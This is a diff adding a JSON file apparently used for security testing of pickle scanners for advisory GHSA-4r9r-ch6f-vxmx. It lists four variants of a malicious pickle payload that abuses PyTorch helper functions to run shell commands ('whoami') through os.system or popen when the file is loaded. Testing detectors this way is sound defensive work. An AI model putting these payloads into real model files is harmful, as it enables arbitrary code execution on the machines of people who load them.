@@ -1,0 +1,36 @@
+{
+ "cve_id": "GHSA-4r9r-ch6f-vxmx",
+ "run_labels": [
+  "rest"
+ ],
+ "variants": [
+  {
+   "variant_id": "original",
+   "operator_id": "identity",
+   "payload_expr": "b'ctorch.utils.bottleneck.__main__\\nrun_cprofile\\n(S\"__import__(\\'os\\').system(\\'whoami\\')\"\\ntR.'",
+   "run_label": "rest",
+   "decision": "accepted"
+  },
+  {
+   "variant_id": "importlib_spell",
+   "operator_id": "F2_code_literal",
+   "payload_expr": "b'ctorch.utils.bottleneck.__main__\\nrun_cprofile\\n(S\"importlib.import_module(\\'os\\').system(\\'whoami\\')\"\\ntR.'",
+   "run_label": "rest",
+   "decision": "accepted"
+  },
+  {
+   "variant_id": "popen_spell",
+   "operator_id": "F2_code_literal",
+   "payload_expr": "b'ctorch.utils.bottleneck.__main__\\nrun_cprofile\\n(S\"__import__(\\'os\\').popen(\\'whoami\\')\"\\ntR.'",
+   "run_label": "rest",
+   "decision": "accepted"
+  },
+  {
+   "variant_id": "collect_env",
+   "operator_id": "F3_gadget",
+   "payload_expr": "b'ctorch.utils.collect_env\\nrun\\n(tR.'",
+   "run_label": "rest",
+   "decision": "accepted"
+  }
+ ]
+}
